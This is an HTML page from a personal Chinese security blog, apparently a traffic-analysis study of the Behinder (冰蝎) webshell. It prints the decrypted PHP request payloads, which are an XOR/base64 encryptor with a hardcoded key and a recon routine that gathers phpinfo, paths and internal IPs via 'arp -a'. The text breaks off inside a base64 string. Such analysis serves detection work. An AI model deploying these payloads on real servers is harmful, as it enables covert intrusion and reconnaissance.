@@ -1,0 +1,1030 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>
+        webshell学习 - 我的静态博客
+    </title>
+    <!-- 引入hightlight.js和CSS样式 -->
+    <link rel="stylesheet" href="/static/css/atom-one-dark.css">
+    <script src="/static/js/highlight.js"></script>
+    <!-- 添加网站图标 icon -->
+    <link rel="icon" type="image/png" href="/static/favicon.png" sizes="192x192">
+    <!-- 导入文章页面样式 -->
+    <link rel="stylesheet" href="/static/css/post.css">
+    <!-- 导入返回顶部按钮样式 -->
+    <link rel="stylesheet" href="/static/css/back-to-top.css">
+    <!-- 导入其他样式 -->
+    <link rel="stylesheet" href="/static/css/other.css">
+    <!-- 导入全局样式 -->
+    <link rel="stylesheet" href="/static/css/global.css">
+    <!-- 导入搜索框前端js文件 -->
+    <script src="/static/js/search-client.js"></script>
+    <script src="/static/js/back-to-top.js"></script>
+
+    <style>
+        /* 📌 步骤 1: 定义本地可变字体 */
+        @font-face {
+            /* 设定一个清晰的本地字体名称 */
+            font-family: 'Noto Sans SC VF';
+            /* 定义此可变字体支持的字重范围（通常是 100 到 900） */
+            font-weight: 100 900;
+            font-style: normal;
+            /* 引用本地文件路径，确保路径正确 */
+            src: url('/static/fonts/NotoSansSC-VariableFont_wght.woff2') format('woff2-variations');
+        }
+
+        a {
+            /* color: var(--primary-color); */
+            text-decoration: none;
+            transition: color 0.2s ease-in-out;
+        }
+
+        /* 鼠标移到文章标题显示下划线，不好看，去掉 */
+        /* .page-container a:hover {
+            color: #1d4ed8;
+            text-decoration: underline;
+        } */
+
+
+        /* --- 页面主体布局 --- */
+        .page-container {
+            display: flex;
+            max-width: 1400px;
+            margin: 18px auto;
+            /*改变与顶部导航栏的间距*/
+            padding: 0 20px;
+            gap: 40px;
+            align-items: flex-start;
+            position: relative;
+        }
+
+        /* 【美化 3】卡片阴影和交互优化 */
+        .main-content {
+            flex: 1;
+            min-width: 0;
+            background: var(--card-bg);
+            padding: 40px;
+            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.05), 0 2px 4px -1px rgba(0, 0, 0, 0.03);
+            border-radius: 16px;
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+
+        /* 【TOC 容器占位符】 */
+        .sidebar {
+            width: var(--sidebar-width);
+            flex-shrink: 0;
+        }
+
+        /* --- 目录样式：固定定位 + 内部滚动 --- */
+
+        /* 1. 目录卡片：固定定位到视口右侧 */
+        .toc-container {
+            background: var(--card-bg);
+            padding: 20px;
+            border-radius: 12px;
+            box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.05);
+            transition: all 0.3s;
+
+            /* 核心修复：固定定位到右侧视口 */
+            /* 避开 Header */
+            position: fixed;
+            top: 90px;
+            /* 计算容器居中后，TOC 应该在的位置 */
+            bottom: 10px;
+            /*TOC往右边移动一点，减了20px*/
+            right: calc((100vw - 1200px) / 2 - 120px);
+            width: var(--sidebar-width);
+            z-index: 90;
+            /* 限制最大高度，防止目录列表过长超出视口 */
+            /* 100vh - 顶部间距(100px) - 底部间距(20px) */
+            max-height: calc(100vh - 120px);
+
+
+            /* 允许卡片内内容滚动 */
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* 2. 目录列表：添加滚动条 */
+        #toc {
+            flex-grow: 1;
+            overflow-y: auto;
+            /* 核心：让目录列表内部出现滚动条 */
+            padding-right: 15px;
+            /* 防止滚动条覆盖文本 */
+        }
+
+        .toc-title {
+            margin-top: 0;
+            font-size: 1.1rem;
+            color: #111827;
+            font-weight: 700;
+            margin-bottom: 15px;
+            flex-shrink: 0;
+        }
+
+        .toc-list,
+        .toc-list ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        .toc-item {
+            margin-bottom: 8px;
+        }
+
+        .toc-link {
+            color: #4b5563;
+            text-decoration: none;
+            display: block;
+            padding: 4px 0;
+            font-size: 0.95rem;
+            border-left: 2px solid transparent;
+            padding-left: 10px;
+            margin-left: -12px;
+        }
+
+        .toc-level-2 {
+            padding-left: 10px;
+            font-weight: 500;
+        }
+
+        .toc-level-3 {
+            padding-left: 25px;
+            font-size: 0.9rem;
+        }
+
+        .toc-level-4 {
+            /* 【缩进】比 toc-level-3 (25px) 增加 15px 左右 */
+            padding-left: 40px;
+            /* 【字号】比 toc-level-3 (0.9rem) 略小，或保持一致 */
+            font-size: 0.85rem;
+            /* 【字重】使用 normal (400) 或更轻 */
+            font-weight: normal;
+            /* 或 400 */
+        }
+
+        /* 确保激活状态样式应用到 #toc 内的所有 a 标签 */
+        .toc-container a.active {
+            /* 1. 文字颜色改为 白色 */
+            color: #ffffff !important;
+            font-weight: 700;
+            border-left-color: #00c4b6 !important;
+            background-color: #00c4b6;
+            /* 设置圆角样式 */
+            border-radius: 8px;
+        }
+
+        /* 并且原有的非激活状态样式也要作用于所有 a 标签 */
+        .toc-link,
+        #toc a {
+            /* 确保这里包含所有 a 标签 */
+            color: #4b5563;
+            text-decoration: none;
+            display: block;
+            padding: 4px 0;
+            font-size: 0.95rem;
+            border-left: 2px solid transparent;
+            padding-left: 10px;
+            margin-left: -12px;
+        }
+
+        /* 升级后的鼠标悬停样式，确保优先级足够高 */
+        .toc-link:hover,
+        #toc a:hover {
+            color: var(--primary-color);
+            border-left-color: var(--primary-color);
+        }
+
+
+        /* --- 文章内容样式 (保持不变) --- */
+        .post-title {
+            margin-top: 0;
+            font-size: 2.25rem;
+            color: #111827;
+            letter-spacing: -0.025em;
+            font-weight: 800;
+        }
+
+        /* 【美化 6】行内代码块样式 */
+        .article-content code:not(.hljs) {
+            background-color: var(--inline-code-bg);
+            color: var(--inline-code-color);
+            padding: 2px 6px;
+            margin: 0 2px;
+            border-radius: 4px;
+            font-family: 'SFMono-Regular', Consolas, 'Liberation Mono', Menlo, monospace;
+            font-size: 0.95em;
+            white-space: nowrap;
+        }
+
+        /* --- Mac 风格代码块样式 (保持不变) --- */
+        .mac-code-block {
+            background: var(--mac-bg-body);
+            border-radius: 10px;
+            box-shadow: 0 20px 25px -5px rgba(0, 0, 0, 0.1), 0 10px 10px -5px rgba(0, 0, 0, 0.04);
+            margin: 2.5em 0;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .mac-code-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            background: var(--mac-bg-header);
+            /* 代码块顶部的深色标题栏，缩小高度，将上下 padding 从 12px 减少到 8px，左右保持 18px */
+            padding: 1px 12px;
+            /*最终改为1px 12px 比较好*/
+            border-bottom: 1px solid var(--mac-border);
+            font-family: sans-serif;
+            user-select: none;
+            cursor: pointer;
+        }
+
+        .mac-header-left {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .mac-dots {
+            display: flex;
+            gap: 8px;
+        }
+
+        .mac-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+        }
+
+        .mac-dot.red {
+            background: #ff5f56;
+            border: 1px solid #e0443e;
+        }
+
+        .mac-dot.yellow {
+            background: #ffbd2e;
+            border: 1px solid #dea123;
+        }
+
+        .mac-dot.green {
+            background: #27c93f;
+            border: 1px solid #1aab29;
+        }
+
+        .lang-label {
+            color: var(--mac-text-muted);
+            font-size: 0.85rem;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .mac-header-actions {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .mac-icon-btn {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            width: 30px;
+            height: 30px;
+            padding: 5px;
+            background: transparent;
+            color: var(--mac-text-muted);
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: all 0.2s;
+            flex-shrink: 0;
+        }
+
+        .mac-icon-btn:hover {
+            background: var(--mac-btn-hover);
+            color: #fff;
+        }
+
+        .mac-icon-btn.copied {
+            color: #34d399;
+        }
+
+        .toggle-btn svg {
+            transition: transform 0.3s ease;
+        }
+
+        .mac-code-block.collapsed .toggle-btn svg {
+            transform: rotate(180deg);
+        }
+
+        .mac-code-body {
+            max-height: 2000px;
+            opacity: 1;
+            transition: all 0.3s ease-in-out;
+            overflow: hidden;
+        }
+
+        .mac-code-block.collapsed .mac-code-body {
+            max-height: 0;
+            opacity: 0;
+            padding: 0;
+        }
+
+        .article-content pre {
+            background: transparent !important;
+            margin: 0 !important;
+            border-radius: 0 !important;
+            padding: 0 !important;
+            display: flex;
+        }
+
+        .article-content pre code.hljs {
+            padding: 20px;
+            overflow-x: auto;
+            font-family: 'SFMono-Regular', Consolas, 'Liberation Mono', Menlo, monospace;
+            font-size: 0.95em;
+            line-height: 1.6;
+            background: transparent;
+            min-width: 0;
+        }
+
+        @media (max-width: 1240px) {
+
+            /* 当视口小于最大宽度时，调整 fixed 元素的 right 属性 */
+            .toc-container {
+                right: 20px;
+                /* 距离视口右侧 20px 间距 */
+            }
+        }
+
+        @media (max-width: 900px) {
+
+            /* 移动端恢复正常流 */
+            .page-container {
+                flex-direction: column;
+                gap: 30px;
+            }
+
+            .sidebar {
+                width: 100%;
+            }
+
+            .toc-container {
+                position: static;
+                top: auto;
+                right: auto;
+                width: 100%;
+                max-height: none;
+                overflow: visible;
+            }
+
+            #toc {
+                overflow-y: visible;
+                padding-right: 0;
+            }
+
+            .main-content {
+                padding: 25px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <header class="header">
+        <div class="header-content">
+            <h1 class="site-title"><a href="/index.html">
+                    我的静态博客
+                </a></h1>
+
+            <div class="search-wrapper">
+                <input type="text" id="searchInput" class="search-input" placeholder="搜索文章...">
+                <div id="searchResults" class="search-results-dropdown"></div>
+            </div>
+
+            <nav class="nav-links">
+                <a href="/index.html">首页</a>
+                <a href="/categories.html">分类</a>
+                <a href="/archives.html">归档</a>
+            </nav>
+        </div>
+    </header>
+
+    <div class="page-container">
+
+        <main class="main-content">
+            <h1 class="post-title">
+                webshell学习
+            </h1>
+
+            <div class="article-meta">
+                <span>📅 发布于 2025年7月23日</span>
+                <span style="margin-left: 15px;">📂 分类: 安全工具使用</span>
+            </div>
+
+            <article class="article-content">
+                <h1 id="冰蝎" tabindex="-1"><a class="header-anchor" href="#冰蝎"><span>冰蝎</span></a></h1>
+<h2 id="流量分析" tabindex="-1"><a class="header-anchor" href="#流量分析"><span>流量分析</span></a></h2>
+<p>参考： <a href="https://www.freebuf.com/sectool/355425.html">https://www.freebuf.com/sectool/355425.html</a></p>
+<p>使用 <code>default_xor_base64</code> 协议，上传生成好的 shell 文件，使用 wireshark 进行抓包。抓取冰蝎连接 shell 时的流量。在 wireshark 里，右键进行 tcp 流的追踪。</p>
+<h3 id="第一次请求" tabindex="-1"><a class="header-anchor" href="#第一次请求"><span>第一次请求</span></a></h3>
+<p><img src="/static/images/安全工具使用/images/image-20230512124403747.png" alt="" class="post-image"></p>
+<p>将加密的内容进行解密，得到如下代码。（解密操作可以在冰蝎的<strong>传输协议配置页面下方</strong>进行解密，中文有乱码）</p>
+<pre><code class="language-php">&lt;?php  
+@error_reporting(0);  
+function main($content)  
+{  
+    $result = array();  
+    $result[&quot;status&quot;] = base64_encode(&quot;success&quot;);  
+    $result[&quot;msg&quot;] = base64_encode($content);  
+    @session_start();  //初始化session，避免connect之后直接background，后续getresult无法获取cookie  
+    echo encrypt(json_encode($result));  
+}  
+  
+function Encrypt($data)  
+{  
+    $key = &quot;e45e329feb5d925b&quot;;  
+    for ($i = 0; $i &lt; strlen($data); $i++) {  
+        $data[$i] = $data[$i] ^ $key[$i + 1 &amp; 15];  
+    }    $bs = &quot;base64_&quot; . &quot;encode&quot;;  
+    $after = $bs($data . &quot;&quot;);  
+    return $after;  
+}  
+  
+$content = &quot;SndLeGxON2J3MUt3akFXSWZVR2pYbXJzNVFQTHF3VXI4UUNJTG52WVVWeDNJOTBobFNUbTNETTAxN0YybFRPS3BjQ3Z2NzNCa1phbFNWaHNQSmtYSmdEdHp0RTdQbFVCbm94QzNDbGtaVmJ1RGkwVGI0Q3NhbnFPdHJRS0p6M2JmUmFObWhYV0drYjJiaXB6c2xRMHNaZmJpTldkVlpNZVlQYkJJcnFzNlljZnlOZFpYUHRGa2doN1dGN3N1d1BaUHlHODJkSUlYWGF6dWhVQVBBZWZjSEhqSzhCTW9GRzVLSTNZYnppeGJzQjkxaktNNFlaSXF2RUcxOFluaFhxSUVQS2xUNG5DREJWa0o5TFBRdTRlS2ljWEM4MUpWTEtEVFg2V2NFRGMxaU8ydXdURXFjN1VjUFBJWVRLSFg3R0ZraEwzQWR0c05YT3oybGduYlZHZlUwQ1ZzcHU5VG03RUI5ZFk3cHBpd0FyVDNzNlNPQXJWRVNZUlprcFdFclNiZExYWUhabHVBM05vTnlsTkliS01XN2pyNFgxMm81MVJ5bnV2a3RCSEdHR2pCM3BSREkyTW9wM2UwUWRQSlJxWjNwdTRjZlpZUlMyd0ZYWnpsMlBkY2J4TXd2aVJyVkk2U0twWDdiVHFhbjIyWVlUZ05yNzhPbnNjSDZhV2hBZU82ODVjc0hTV3Vid0Zhd1drNGJ6RmFuV0JiOTM1eEZJdmVIbFZDV1BnR3BZTklJTlFaT2VRUXRzTkhjNmZDUlZrZnJtNGZRYmdyR1hWZUtPTG13T2FKWGRoWnB0VWpudjJhY0FFZ2kyaG9rNHhKUmYxNjlESHpPYlkwZndjYzVBY0lkMzluVGNSb2s5RmdHMWpKODcwcmk2amdhNmhEVzZkU28ySTFXVkd1YW1KcENWNFZyUnRDMkZHTzhvRk9tTXp6NTA3MjgycXYyam1jMnhIcjhzd3FSTHFsaUdwSHBiOFd1VDBybmtjNjVWMlJPdXExM0NkMGVla3VEb05PVG9CWExMcTJvQ1p1cEwxMEZ0MUg0ZlNod2Z1TWx6NkpZcU96RlVadGdMbUJ4RjZ6SXdnMnlTT25PaEdFSGIyTzFydGVPMWJFV0pkV1cxeG1hNklYbENnZ200NUxsYUx2Q1VBVEFmYVRGdTdSOXFLYUN0cjdWY0FnUFFETTM0VURnbnF1RE03Z21FckhyUHJ3WVZwcDZOakhnc093MkhndlE1WUlURUdMTm1WMkllaG03N2h4VXFBQm4xQ1lNMm1iT2g5b3lnNU1YRm9SdEoxRnVxY1Q0VkdTYXJwbmppcjZCenhmNEVyYlhvSmprNmZzYWZjR0N2RkZtZFZSTEFRODNNeDFxR0FOaDdXSHBNdDN1d09ZMjA1Tm5xTFBTOXUwRUVtbXU0Y29GWXdrNnk1UDJkNWpBeTYwb0tBSHh4QWV0eHFwZ3V1clV4NFZtb25ZTEhPOGc5bnplUmlLYmNQOTFGb1RKWTRVWWEwbkQwdEFIbmdUSmluNDNNZWVlaE92TzRQR2RLbzNzM25qSER3dmdiMXhhMlBJS3FzNkRFa3VNT2pva3RuZm5iazhhTnpQZWNxblBEN3R3cnRVOFZDWXJvZjhNUUhHTmNndEFHUVEzamJHeUkwV1kxSVBTYmpuWWpvUm5raXNwaHh6SlpGU1NVOTQ5cnYzMTdkak5tUnBXbXI0Ym9rMU5KOVFWckl4WHJWekh5Q2Vhc0ZUTWdrMFh2WTFJYnNvMU1PZExjMkxUbmYwc09IUFlkcGFtemZJNVc5YmZyQkFSVjdZZkFuazNMMldacHVNdGNlelhuVWZVdE13aUU2TjFxNmtKczc4WmJIYVVtRnBhVmJOYnNTUFIza1BiTGJaY1B6ZHFKTDFPek5aQmhiR0tmcWNmOUZzeFJUTUk5WVdzV2RVOFBUaFM0UWhKT2R6aHRYVXBzVFhTaXg4Vk9CT1dkdGUwWXZKYlBMMkRMQkV5dWRVMzl1VzRQdks1Z2JrVk1TZUxKanI2aHJORk1hM3hnVkVoNG1NNWV5SHdmSGhJa2xtOWsyODBHSURlb0hLUDl1TVo2ZWV3am4zMm15TG1jNG1pWHVoWkV4MVc2OUtJTUxEak9EYXdFZDBQeXZ6cjVhRFAzZnFLRU4zZUIwVjBEd2hQQ3JaaElrcGJqVXpHSlRpTURBTWNCNEVvWjBRa2pORlFiczR6b0tUeFlyNHNBT3Y=&quot;;  
+$content = base64_decode($content);  
+main($content);
+</code></pre>
+<h3 id="第一次响应" tabindex="-1"><a class="header-anchor" href="#第一次响应"><span>第一次响应</span></a></h3>
+<p>在冰蝎的传输协议下方将响应内容进行解密，得到 status 和 msg 。</p>
+<p>status 解码：success</p>
+<p>msg 和第一次请求中的 content 是一样的。</p>
+<pre><code class="language-http">{&quot;status&quot;:&quot;c3VjY2Vzcw==&quot;,&quot;msg&quot;:&quot;SndLeGxON2J3MUt3akFXSWZVR2pYbXJzNVFQTHF3VXI4UUNJTG52WVVWeDNJOTBobFNUbTNETTAxN0YybFRPS3BjQ3Z2NzNCa1phbFNWaHNQSmtYSmdEdHp0RTdQbFVCbm94QzNDbGtaVmJ1RGkwVGI0Q3NhbnFPdHJRS0p6M2JmUmFObWhYV0drYjJiaXB6c2xRMHNaZmJpTldkVlpNZVlQYkJJcnFzNlljZnlOZFpYUHRGa2doN1dGN3N1d1BaUHlHODJkSUlYWGF6dWhVQVBBZWZjSEhqSzhCTW9GRzVLSTNZYnppeGJzQjkxaktNNFlaSXF2RUcxOFluaFhxSUVQS2xUNG5DREJWa0o5TFBRdTRlS2ljWEM4MUpWTEtEVFg2V2NFRGMxaU8ydXdURXFjN1VjUFBJWVRLSFg3R0ZraEwzQWR0c05YT3oybGduYlZHZlUwQ1ZzcHU5VG03RUI5ZFk3cHBpd0FyVDNzNlNPQXJWRVNZUlprcFdFclNiZExYWUhabHVBM05vTnlsTkliS01XN2pyNFgxMm81MVJ5bnV2a3RCSEdHR2pCM3BSREkyTW9wM2UwUWRQSlJxWjNwdTRjZlpZUlMyd0ZYWnpsMlBkY2J4TXd2aVJyVkk2U0twWDdiVHFhbjIyWVlUZ05yNzhPbnNjSDZhV2hBZU82ODVjc0hTV3Vid0Zhd1drNGJ6RmFuV0JiOTM1eEZJdmVIbFZDV1BnR3BZTklJTlFaT2VRUXRzTkhjNmZDUlZrZnJtNGZRYmdyR1hWZUtPTG13T2FKWGRoWnB0VWpudjJhY0FFZ2kyaG9rNHhKUmYxNjlESHpPYlkwZndjYzVBY0lkMzluVGNSb2s5RmdHMWpKODcwcmk2amdhNmhEVzZkU28ySTFXVkd1YW1KcENWNFZyUnRDMkZHTzhvRk9tTXp6NTA3MjgycXYyam1jMnhIcjhzd3FSTHFsaUdwSHBiOFd1VDBybmtjNjVWMlJPdXExM0NkMGVla3VEb05PVG9CWExMcTJvQ1p1cEwxMEZ0MUg0ZlNod2Z1TWx6NkpZcU96RlVadGdMbUJ4RjZ6SXdnMnlTT25PaEdFSGIyTzFydGVPMWJFV0pkV1cxeG1hNklYbENnZ200NUxsYUx2Q1VBVEFmYVRGdTdSOXFLYUN0cjdWY0FnUFFETTM0VURnbnF1RE03Z21FckhyUHJ3WVZwcDZOakhnc093MkhndlE1WUlURUdMTm1WMkllaG03N2h4VXFBQm4xQ1lNMm1iT2g5b3lnNU1YRm9SdEoxRnVxY1Q0VkdTYXJwbmppcjZCenhmNEVyYlhvSmprNmZzYWZjR0N2RkZtZFZSTEFRODNNeDFxR0FOaDdXSHBNdDN1d09ZMjA1Tm5xTFBTOXUwRUVtbXU0Y29GWXdrNnk1UDJkNWpBeTYwb0tBSHh4QWV0eHFwZ3V1clV4NFZtb25ZTEhPOGc5bnplUmlLYmNQOTFGb1RKWTRVWWEwbkQwdEFIbmdUSmluNDNNZWVlaE92TzRQR2RLbzNzM25qSER3dmdiMXhhMlBJS3FzNkRFa3VNT2pva3RuZm5iazhhTnpQZWNxblBEN3R3cnRVOFZDWXJvZjhNUUhHTmNndEFHUVEzamJHeUkwV1kxSVBTYmpuWWpvUm5raXNwaHh6SlpGU1NVOTQ5cnYzMTdkak5tUnBXbXI0Ym9rMU5KOVFWckl4WHJWekh5Q2Vhc0ZUTWdrMFh2WTFJYnNvMU1PZExjMkxUbmYwc09IUFlkcGFtemZJNVc5YmZyQkFSVjdZZkFuazNMMldacHVNdGNlelhuVWZVdE13aUU2TjFxNmtKczc4WmJIYVVtRnBhVmJOYnNTUFIza1BiTGJaY1B6ZHFKTDFPek5aQmhiR0tmcWNmOUZzeFJUTUk5WVdzV2RVOFBUaFM0UWhKT2R6aHRYVXBzVFhTaXg4Vk9CT1dkdGUwWXZKYlBMMkRMQkV5dWRVMzl1VzRQdks1Z2JrVk1TZUxKanI2aHJORk1hM3hnVkVoNG1NNWV5SHdmSGhJa2xtOWsyODBHSURlb0hLUDl1TVo2ZWV3am4zMm15TG1jNG1pWHVoWkV4MVc2OUtJTUxEak9EYXdFZDBQeXZ6cjVhRFAzZnFLRU4zZUIwVjBEd2hQQ3JaaElrcGJqVXpHSlRpTURBTWNCNEVvWjBRa2pORlFiczR6b0tUeFlyNHNBT3Y=&quot;}
+</code></pre>
+<h3 id="第二次请求" tabindex="-1"><a class="header-anchor" href="#第二次请求"><span>第二次请求</span></a></h3>
+<p>解密后的代码</p>
+<pre><code class="language-php">error_reporting(0);  
+function main($whatever)  
+{  
+    $result = array();  
+    ob_start();  
+    phpinfo();  
+    $info = ob_get_contents();  
+    ob_end_clean();  
+    $driveList = &quot;&quot;;  
+    if (stristr(PHP_OS, &quot;windows&quot;) || stristr(PHP_OS, &quot;winnt&quot;)) {  
+        for ($i = 65; $i &lt;= 90; $i++) {  
+            $drive = chr($i) . ':/';  
+            file_exists($drive) ? $driveList = $driveList . $drive . &quot;;&quot; : '';  
+        }    } else {  
+        $driveList = &quot;/&quot;;  
+    }    $currentPath = getcwd();  
+    //echo &quot;phpinfo=&quot;.$info.&quot;\n&quot;.&quot;currentPath=&quot;.$currentPath.&quot;\n&quot;.&quot;driveList=&quot;.$driveList;  
+    $osInfo = PHP_OS;  
+    $arch = &quot;64&quot;;  
+    if (PHP_INT_SIZE == 4) {  
+        $arch = &quot;32&quot;;  
+    }    $localIp = gethostbyname(gethostname());  
+    if ($localIp != $_SERVER['SERVER_ADDR']) {  
+        $localIp = $localIp . &quot; &quot; . $_SERVER['SERVER_ADDR'];  
+    }    $extraIps = getInnerIP();  
+    foreach ($extraIps as $ip) {  
+        if (strpos($localIp, $ip) === false) {  
+            $localIp = $localIp . &quot; &quot; . $ip;  
+        }    }    $basicInfoObj = array(  
+        &quot;basicInfo&quot; =&gt; base64_encode($info),  
+        &quot;driveList&quot; =&gt; base64_encode($driveList),  
+        &quot;currentPath&quot; =&gt; base64_encode($currentPath),  
+        &quot;osInfo&quot; =&gt; base64_encode($osInfo),  
+        &quot;arch&quot; =&gt; base64_encode($arch),  
+        &quot;localIp&quot; =&gt; base64_encode($localIp));  
+    //echo json_encode($result);  
+    $result[&quot;status&quot;] = base64_encode(&quot;success&quot;);  
+    $result[&quot;msg&quot;] = base64_encode(json_encode($basicInfoObj));  
+    //echo json_encode($result);  
+    //echo openssl_encrypt(json_encode($result), &quot;AES128&quot;, $key);    echo encrypt(json_encode($result));  
+}  
+  
+function getInnerIP()  
+{  
+    $result = array();  
+    if (is_callable(&quot;exec&quot;)) {  
+        $result = array();  
+        exec('arp -a', $sa);  
+        foreach ($sa as $s) {  
+            if (strpos($s, '---') !== false) {  
+                $parts = explode(' ', $s);  
+                $ip = $parts[1];  
+                array_push($result, $ip);  
+            }            //var_dump(explode(' ',$s));  
+            //array_push($result, explode(' ', $s)[1]);        }  
+    }    return $result;  
+}  
+  
+function Encrypt($data)  
+{  
+    $key = &quot;e45e329feb5d925b&quot;;  
+    for ($i = 0; $i &lt; strlen($data); $i++) {  
+        $data[$i] = $data[$i] ^ $key[$i + 1 &amp; 15];  
+    }    $bs = &quot;base64_&quot; . &quot;encode&quot;;  
+    $after = $bs($data . &quot;&quot;);  
+    return $after;  
+}  
+  
+$whatever = &quot;RTBlREd1QlVUUHdkRE5FbDlEWXJXZE10dklRdHNWSE1yRE9UZk1MZzFIVWdsekRFc2NDTkZkeHhhZjBnN29EWndkcFh3bmh4OEs3eEducWF6Skk3eUxhS1hNeDB3UzNDZU5MT1V6TTI4YVFjM0JwN2g3OWt6Qm5DU2Rzc1dWNkprQnRNd2dpTGhqYVdmNHdpN2RiWkp4WW9ORndpVGFWbEVJdFU4U2VrYlIxY05ZS0RES3FtOWt0N1lrRFI0clV3VktmcHlKMFlFZkxNRVVHbllQaGI2U2VSOVp4ZWc4ODhJSHNxZktPdm54YVY0Sm9jVm9GVVVpU0lZRjcwOEZyWW5WMThaRkJUYlliUzdXRVN3c2FEUm85T2FXRzd2bVpBbk9WdE00ZHdlYjVaMmExVHlXNXM0V1kwVkJzWDhyZnJ3WHJ4NU1kUkxkTFpseEhSOUVhQmFsM0k4SHJtOGxxTm0ySzNXc0EwTzQ3OVppVW5WTnFZMmNzdU4zS3cwZ3VVVFpGQ0N3d1h5WkhuVGJsOWdwZW54OWN2YmFxZFZHcFA1NFZOZUxmOXJtcWtYUVJxc3RVaTVKblhnQm8xZ0llT1VVNFJCVGoyVXR2eGFkcXN4MWNoMGprc1ZJYTdPM2w3NlYxRW5NajBuR3JmMDVtUjlYdFFwakU0cjBJVGx4Z29uc0xYbU55Z2F6b3lza29haXlVMjVxMHlBejM3NlIwQkJhYTlIWVcwMWpvNTNtT1RXVzd2cEtMZWFiRVN4elFoNmlDNlZJSndPbTJka3ZIUXJjVGRkeXdVOVdVbE4zQ0ZlOTJ1blFMTGZiYndDcnRwUHl2SGd3QkRoMUY1S2RnMFJ6eHFBYmJGYzVIUGFqSUJlWVpXbEsybjRaZjlyVWJBYnhtbWU2ZTJYeEFOdnEzTVAzWE50ZkxDc05QUmcwVGR4dk5DRjFVZlk4ZFFiY3pnTTF3MFMxeUpTeWtmTG4yOW5kY3l5dlJjUHN6ckpNMEVrbERONllOaVJGd2lKdGJKd3BVMENBdXBlbU1iZDlDU2ZydTJPZVN6ZGxaVjlFRnNibWJnQUNZckMzVFFHRFVjT01LNlY1MGx2c09ydWhzbHdPdUtvZHIyRFN4cnFSU0ZUYmE5NEI3OGVoaVpOR1NjMkZrMEJZaFNneTRoU204REdzdVVTMG40dUxIdjV6ZzltMXo0VDNBOVREQURHeUZXTHdNdmJiUksybEt1enNZ&quot;;  
+$whatever = base64_decode($whatever);  
+main($whatever);
+</code></pre>
+<h3 id="第二次响应" tabindex="-1"><a class="header-anchor" href="#第二次响应"><span>第二次响应</span></a></h3>
+<p>在冰蝎的传输协议下方将响应内容进行解密，得到 status 和 msg 。</p>
+<p>复制下方的 msg 内容，使用 base 64 进行解码。解码后会得到 basicInfo 字段，复制这个字段的值在进行一次 base 64 解码，就得到明文数据了。（msg 字段太长了，下面只是开头的一小部分，可以解码一小部分）</p>
+<pre><code class="language-http">{&quot;status&quot;:&quot;c3VjY2Vzcw==&quot;,&quot;msg&quot;:&quot;eyJiYXNpY0luZm8iOiJQQ0ZFVDBOVVdWQkZJR2gwYld3Z1VGVkNURWxESUNJdEx5OVhNME12TDBSVVJDQllTRlJOVENBeExqQWdWSEpoYm5OcGRHbHZibUZzTHk5RlRpSWdJa1JVUkM5NGFIUnRiREV0ZEhKaGJuTnBkR2x2Ym1Gc0xtUjBaQ0krQ2p4b2RHMXNJSGh0Ykc1elBTSm9kSFJ3T2k4dmQzZDNMbmN6TG05eVp5OHhPVGs1TDNob2RHMXNJajQ4YUdWaFpENEtQSE4wZVd4bElIUjVjR1U5SW5SbGVIUXZZM056SWo0S1ltOWtlU0I3WW1GamEyZHliM1Z1WkMxamIyeHZjam9nSTJabVpqc2dZMjlzYjNJNklDTXlNakk3SUdadmJuUXRabUZ0YVd4NU9pQnpZVzV6TFhObGNtbG1PMzBLY0hKbElIdHRZWEpuYVc0NklEQTdJR1p2Ym5RdFptRnRhV3g1T2lCdGIyNXZjM0JoWTJVN2ZRcGhPbXhwYm1zZ2UyTnZiRzl5T2lBak1EQTVPeUIwWlhoMExXUmxZMjl5WVhScGIyNDZJRzV2Ym1VN0lHSmhZMnRuY205MWJtUXRZMjlzYjNJNklDTm1abVk3ZlFwaE9taHZkbVZ5SUh0MFpYaDBMV1JsWTI5eVlYUnBiMjQ2SUhWdVpHVnliR2x1WlR0OUNuUmhZbXhsSUh0aWIzSmtaWEl0WTI5c2JHRndjMlU2SUdOdmJHeGhjSE5sT3lCaWIzSmtaWEk2SURBN0lIZHBaSFJvT2lBNU16UndlRHNnWW05NExYTm9ZV1J2ZHpvZ01YQjRJREp3ZUNBemNIZ2dJMk5qWXp0OUNpNWpaVzUwWlhJZ2UzUmxlSFF0WVd4cFoyNDZJR05sYm5SbGNqdDlDaTVqWlc1MFpYSWdkR0ZpYkdVZ2UyMWhjbWRwYmpvZ01XVnRJR0YxZEc4N0lIUmxlSFF0WVd4cFoyNDZJR3hsWm5RN2ZRb3VZMlZ1ZEdWeUlIUm9JSHQwWlhoMExXRnNhV2R1T2lCalpXNTBaWElnSVdsdGNHOXlkR0Z1ZER0OUNuUmtMQ0IwYUNCN1ltOXlaR1Z5T2lBeGNIZ2djMjlzYVdRZ0l6WTJOanNnWm05dWRDMXphWHBsT2lBM05TVTdJSFpsY25ScFkyRnNMV0ZzYVdkdU9pQmlZWE5sYkdsdVpUc2djR0ZrWkdsdVp6b2dOSEI0SURWd2VEdDlDbWd4SUh0bWIyNTBMWE5wZW1VNklERTFNQ1U3ZlFwb01pQjdabTl1ZEMxemFYcGxPaUF4TWpVbE8zMEtMbkFnZTNSbGVIUXRZV3hwWjI0NklHeGxablE3ZlFvdVpTQjdZbUZqYTJkeWIzVnVaQzFqYjJ4dmNqb2dJMk5qWmpzZ2QybGtkR2c2SURNd01IQjRPeUJtYjI1MExYZGxhV2RvZERvZ1ltOXNaRHQ5Q2k1b0lIdGlZV05yWjNKdmRXNWtMV052Ykc5eU9pQWpPVGxqT3lCbWIyNTBMWGRsYVdkb2R